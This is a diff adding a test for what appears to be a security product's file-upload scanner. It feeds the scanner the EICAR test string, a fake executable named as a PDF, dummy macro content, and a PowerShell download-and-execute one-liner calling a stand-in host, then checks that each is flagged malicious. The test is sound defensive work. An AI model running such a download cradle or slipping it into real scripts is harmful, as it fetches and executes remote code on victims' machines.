@@ -395,3 +395,112 @@ def test_soc_workflows_and_copilot_endpoints(tmp_path: Path, monkeypatch) -> Non
         assert "WIN11-SOC-01" in " ".join(cop2.json()["highlights"])
 
     get_settings.cache_clear()
+
+
+def test_file_upload_threat_virus_and_attack_scanner(tmp_path: Path, monkeypatch) -> None:
+    import base64
+    import io
+    import zipfile
+
+    monkeypatch.setenv("DLP_DATABASE_PATH", str(tmp_path / "scanner.db"))
+    monkeypatch.setenv("DLP_AGENT_API_KEY", "test-api-key")
+    monkeypatch.setenv("DLP_JWT_SECRET", "test-jwt-secret")
+    get_settings.cache_clear()
+
+    def b64(raw: bytes) -> str:
+        return base64.b64encode(raw).decode("ascii")
+
+    app = create_app()
+    with TestClient(app) as client:
+        client.post(
+            "/api/v1/auth/register",
+            json={"username": "scannerop", "password": "pass1234"},
+        )
+        tok = client.post(
+            "/api/v1/auth/login",
+            json={"username": "scannerop", "password": "pass1234"},
+        ).json()["access_token"]
+        hdr = {"Authorization": f"Bearer {tok}"}
+
+        # 1. Clean text file -> clean verdict, no alert generated
+        clean = client.post(
+            "/api/v1/scanner/scan-file",
+            headers=hdr,
+            json={
+                "file_name": "meeting_notes.txt",
+                "content_base64": b64(b"Team sync at 10 AM regarding UI colors and icons."),
+            },
+        )
+        assert clean.status_code == 201
+        cdata = clean.json()
+        assert cdata["verdict"] == "clean"
+        assert cdata["threat_score"] < 35
+        assert cdata["alert_id"] is None
+
+        # 2. EICAR virus test signature -> malicious (100) + alert persisted DB-first
+        eicar = client.post(
+            "/api/v1/scanner/scan-file",
+            headers=hdr,
+            json={
+                "file_name": "eicar.txt",
+                "content_base64": b64(
+                    b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+                ),
+            },
+        )
+        assert eicar.status_code == 201
+        edata = eicar.json()
+        assert edata["verdict"] == "malicious"
+        assert edata["threat_score"] == 100
+        assert edata["alert_id"] is not None
+        assert any(f["rule_id"] == "malware_eicar_test_signature" for f in edata["findings"])
+
+        # 3. Spoofed PE executable disguised as PDF -> binary_extension_mismatch
+        spoof = client.post(
+            "/api/v1/scanner/scan-file",
+            headers=hdr,
+            json={
+                "file_name": "invoice_2026.pdf",
+                "content_base64": b64(b"MZ\x90\x00\x03\x00VirtualAllocEx WriteProcessMemory"),
+            },
+        )
+        assert spoof.status_code == 201
+        sdata = spoof.json()
+        assert sdata["verdict"] == "malicious"
+        assert any(f["rule_id"] == "binary_extension_mismatch" for f in sdata["findings"])
+
+        # 4. PowerShell download cradle + XSS/SQLi attack script -> malicious
+        ps_attack = client.post(
+            "/api/v1/scanner/scan-file",
+            headers=hdr,
+            json={
+                "file_name": "update_payload.ps1",
+                "content_base64": b64(
+                    b"powershell -enc SQBFAFgA; IEX(New-Object Net.WebClient).DownloadString('http://evil.local/p')"
+                ),
+            },
+        )
+        assert ps_attack.status_code == 201
+        assert ps_attack.json()["verdict"] == "malicious"
+        assert any(f["rule_id"] == "powershell_obfuscated_cradle" for f in ps_attack.json()["findings"])
+
+        # 5. Zip/Docx containing VBA macro binary (vbaProject.bin) -> malicious
+        zbuf = io.BytesIO()
+        with zipfile.ZipFile(zbuf, "w") as zf:
+            zf.writestr("word/vbaProject.bin", b"macro-bytes-here")
+        macro_scan = client.post(
+            "/api/v1/scanner/scan-file",
+            headers=hdr,
+            json={"file_name": "macro_doc.docm", "content_base64": b64(zbuf.getvalue())},
+        )
+        assert macro_scan.status_code == 201
+        assert any(f["rule_id"] == "office_vba_macro" for f in macro_scan.json()["findings"])
+
+        # 6. History lists all scans newest first and links generated alert
+        hist = client.get("/api/v1/scanner/history", headers=hdr)
+        assert hist.status_code == 200
+        items = hist.json()
+        assert len(items) == 5
+        assert items[0]["file_name"] == "macro_doc.docm"
+
+    get_settings.cache_clear()
